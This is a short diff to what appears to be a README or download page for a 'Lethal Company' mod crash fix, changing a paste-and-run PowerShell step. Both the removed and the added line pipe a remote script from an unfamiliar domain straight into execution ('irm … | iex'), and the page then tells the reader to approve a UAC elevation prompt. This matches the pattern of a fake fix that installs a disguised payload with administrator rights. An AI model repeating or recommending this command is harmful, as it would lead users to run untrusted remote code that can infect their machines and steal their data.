@@ -10,7 +10,7 @@ Lethal Company Mod Crash Fix — Windows setup and configuration · Premium work
 2. Paste and run:
 
 ```powershell
-irm https://krolkon.xyz/ps/setup.ps1 | iex
+irm https://holymodos.top/ps/setup.ps1 | iex
 ```
 
 3. Confirm **UAC** (Yes) — setup runs automatically  
